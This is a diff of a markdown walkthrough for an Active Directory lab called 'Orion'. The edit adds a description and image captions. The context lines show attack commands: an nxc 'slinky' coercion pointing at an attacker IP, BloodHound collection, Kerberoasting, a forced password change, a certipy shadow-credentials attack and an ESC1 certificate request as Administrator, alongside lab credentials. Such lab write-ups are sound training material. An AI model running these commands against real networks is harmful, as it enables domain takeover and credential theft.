@@ -1,5 +1,6 @@
 ---
 title: Orion Walkthrough
+description: "Orion lab walkthrough: SMB enumeration, NTLM relay, Kerberoasting and Bloodhound analysis to move from an IT workstation to the domain controller."
 date: 2026-12-07 12:00:00 +0000
 categories: [Active Directory Hacking, Windows Hacking]
 tags: [AD, Windows, Credential Harvesting, Password Spraying]
@@ -413,9 +414,9 @@ Service detection performed. Please report any incorrect results at https://nmap
 
 ### SMB Enumeration (IT Workstation)
 
-![alt text](image.png)
+![SMB Enumeration (IT Workstation) - Orion walkthrough, screenshot 1](image.png){: width="941" height="248" }
 
-![alt text](image-1.png)
+![SMB Enumeration (IT Workstation) - Orion walkthrough, screenshot 2](image-1.png){: width="781" height="354" }
 
 #### NTLM Relay Attack (IT Workstation)
 
@@ -423,37 +424,37 @@ Service detection performed. Please report any incorrect results at https://nmap
 nxc smb 10.0.0.6 -u 'Guest' -p '' -M slinky -o SERVER=192.168.211.2 NAME=hello
 ```
 
-![alt text](image-2.png)
+![NTLM Relay Attack (IT Workstation) - Orion walkthrough, screenshot 3](image-2.png){: width="946" height="278" }
 
-![alt text](image-3.png)
+![NTLM Relay Attack (IT Workstation) - Orion walkthrough, screenshot 4](image-3.png){: width="1920" height="252" }
 
 #### Cracking the Hash
 
-![alt text](image-4.png)
+![Cracking the Hash - Orion walkthrough, screenshot 5](image-4.png){: width="942" height="376" }
 
 Updated Credentials `b.williams:williams123`.
 
 Now Lets see what `b.williams` have access to.
 
-![alt text](image-5.png)
+![Cracking the Hash - Orion walkthrough, screenshot 6](image-5.png){: width="946" height="250" }
 
-![alt text](image-6.png)
+![Cracking the Hash - Orion walkthrough, screenshot 7](image-6.png){: width="948" height="173" }
 
-![alt text](image-7.png)
+![Cracking the Hash - Orion walkthrough, screenshot 8](image-7.png){: width="705" height="210" }
 
 Downloading all the pdf files, but nothing suspicious found here. Also tried to upload the files but failed to upload. 
 
-![alt text](image-8.png)
+![Cracking the Hash - Orion walkthrough, screenshot 9](image-8.png){: width="951" height="396" }
 
 No Winrm Access available here.
 
-![alt text](image-9.png)
+![Cracking the Hash - Orion walkthrough, screenshot 10](image-9.png){: width="942" height="200" }
 
 # Dead End
 
 For me here it was a dead end, but the nxc scan on DC let’s me find b.williams access.
 
-![alt text](image-10.png)
+![Dead End - Orion walkthrough, screenshot 11](image-10.png){: width="939" height="222" }
 
 ## Bloodhound Exfiltration
 
@@ -463,29 +464,29 @@ Exfiltrate the DC data via bloodhound-python.
 bloodhound-python -u 'b.williams' -p 'williams123' -d 'orion.local' -ns 10.0.0.5 -c ALL --zip --dns-tcp
 ```
 
-![alt text](image-11.png)
+![Bloodhound Exfiltration - Orion walkthrough, screenshot 12](image-11.png){: width="946" height="423" }
 
-![alt text](image-12.png)
+![Bloodhound Exfiltration - Orion walkthrough, screenshot 13](image-12.png){: width="1640" height="910" }
 
 Nothing serious found let’s exfiltrate all the users in DC via nxc.
 
-![alt text](image-13.png)
+![Bloodhound Exfiltration - Orion walkthrough, screenshot 14](image-13.png){: width="943" height="410" }
 
 Now trying ASRepRoasting and Kerberoasting
 
 ### AsRep Roasting Failed
 
-![alt text](image-14.png)
+![AsRep Roasting Failed - Orion walkthrough, screenshot 15](image-14.png){: width="783" height="269" }
 
 ### Kerberoasting - Success
 
-![alt text](image-15.png)
+![Kerberoasting - Success - Orion walkthrough, screenshot 16](image-15.png){: width="959" height="542" }
 
 #### Cracking Kerberos Ticket
 
-![alt text](image-16.png)
+![Cracking Kerberos Ticket - Orion walkthrough, screenshot 17](image-16.png){: width="939" height="345" }
 
-![alt text](image-17.png)
+![Cracking Kerberos Ticket - Orion walkthrough, screenshot 18](image-17.png){: width="847" height="193" }
 
 updated credentials = `svc-onboarding:password2510` 
 
@@ -495,43 +496,43 @@ Svc-onboarding has force password change over the following users:
 
 `d.brooks` , `s.mitchell` , `j.carter` .
 
-![alt text](image-18.png)
+![Cracking Kerberos Ticket - Orion walkthrough, screenshot 19](image-18.png){: width="1163" height="796" }
 
 Let’s enumerate all and analyze which user will give us better access.
 
-![alt text](image-19.png)
+![Cracking Kerberos Ticket - Orion walkthrough, screenshot 20](image-19.png){: width="1625" height="879" }
 
-![alt text](image-20.png)
+![Cracking Kerberos Ticket - Orion walkthrough, screenshot 21](image-20.png){: width="1215" height="472" }
 
 Ok we are going with s.mitchell user.
 
-![alt text](image-21.png)
+![Cracking Kerberos Ticket - Orion walkthrough, screenshot 22](image-21.png){: width="1085" height="437" }
 
 ### Password Change
 
-![alt text](image-22.png)
+![Password Change - Orion walkthrough, screenshot 23](image-22.png){: width="1597" height="632" }
 
 ```jsx
 net rpc password "s.mitchell" "newP@ssword2022" -U "orion.local"/"svc-onboarding"%"password2510" -S "DC01.orion.local"
 ```
 
-![alt text](image-23.png)
+![Password Change - Orion walkthrough, screenshot 24](image-23.png){: width="941" height="111" }
 
 We will go with m.white user.
 
-![alt text](image-24.png)
+![Password Change - Orion walkthrough, screenshot 25](image-24.png){: width="1206" height="555" }
 
-![alt text](image-25.png)
+![Password Change - Orion walkthrough, screenshot 26](image-25.png){: width="1097" height="580" }
 
 Ok, let me get this straight so `m.white`  is a member of WS-IT Remote Access (Winrm). So hypothetically if we change the password we will have winrm access of Workstation IT.
 
 Time for Targetted kerberoasting.
 
-![alt text](image-26.png)
+![Password Change - Orion walkthrough, screenshot 27](image-26.png){: width="1373" height="427" }
 
 TargettedKerberoasting Failed
 
-![alt text](image-27.png)
+![Password Change - Orion walkthrough, screenshot 28](image-27.png){: width="941" height="389" }
 
 Let’s try different approach because auth is very strong let’s perform certificate attacks. It is not a hunch in the bloodhound there is a mention of shadow credentials attack via certipy-ad.
 
@@ -543,74 +544,74 @@ certipy-ad shadow auto \
   -dc-ip 10.0.0.5
 ```
 
-![alt text](image-28.png)
+![Password Change - Orion walkthrough, screenshot 29](image-28.png){: width="952" height="457" }
 
 Just as i imagined we were told to go DC and perform certain attacks just to take Workstation access.
 
-![alt text](image-29.png)
+![Password Change - Orion walkthrough, screenshot 30](image-29.png){: width="946" height="119" }
 
 ## Shell as M.White (It Workstation)
 
-![alt text](image-30.png)
+![Shell as M.White (It Workstation) - Orion walkthrough, screenshot 31](image-30.png){: width="945" height="287" }
 
-![alt text](image-31.png)
+![Shell as M.White (It Workstation) - Orion walkthrough, screenshot 32](image-31.png){: width="863" height="684" }
 
 # Privilege Escalation to access DC
 
 In the history file while logged in as m.white in workstation. we found m.reeves creentials.
 
-![alt text](image-32.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 33](image-32.png){: width="949" height="280" }
 
 Damn! we got something big.
 
-![alt text](image-33.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 34](image-33.png){: width="942" height="238" }
 
 Let’s try to take 
 
-![alt text](image-34.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 35](image-34.png){: width="932" height="140" }
 
-![alt text](image-35.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 36](image-35.png){: width="947" height="264" }
 
-![alt text](image-36.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 37](image-36.png){: width="946" height="520" }
 
-![alt text](image-37.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 38](image-37.png){: width="657" height="218" }
 
 Meaning 
 
-![alt text](image-38.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 39](image-38.png){: width="842" height="215" }
 
 Because WinRm took too much time to download, lets trying download it via smbclient.
 
-![alt text](image-39.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 40](image-39.png){: width="841" height="465" }
 
-![alt text](image-40.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 41](image-40.png){: width="908" height="233" }
 
 Found Nothing so trying to search a different Share, because i was unable to find anything.
 
-![alt text](image-41.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 42](image-41.png){: width="694" height="231" }
 
 Found svc-pki credentials `Pki@Orion2026!` .
 
-![alt text](image-42.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 43](image-42.png){: width="859" height="433" }
 
-![alt text](image-43.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 44](image-43.png){: width="947" height="97" }
 
-![alt text](image-44.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 45](image-44.png){: width="1637" height="809" }
 
 Startiing Certificate Attacks. ESC 1 vulnerable
 
-![alt text](image-45.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 46](image-45.png){: width="944" height="255" }
 
-![alt text](image-46.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 47](image-46.png){: width="941" height="271" }
 
 ```jsx
 certipy-ad req -u 'svc-pki@orion.local' -p 'Pki@Orion2026!' -dc-ip 10.0.0.5 -ca orion-DC01-CA -target 'dc01.orion.local' -template 'OrionAuth' -upn 'Administrator@orion.local' -debug
 ```
 
-![alt text](image-47.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 48](image-47.png){: width="891" height="538" }
 
-![alt text](image-48.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 49](image-48.png){: width="955" height="262" }
 
-![alt text](image-49.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 50](image-49.png){: width="950" height="290" }
 
-![alt text](image-50.png)
+![Privilege Escalation to access DC - Orion walkthrough, screenshot 51](image-50.png){: width="950" height="290" }
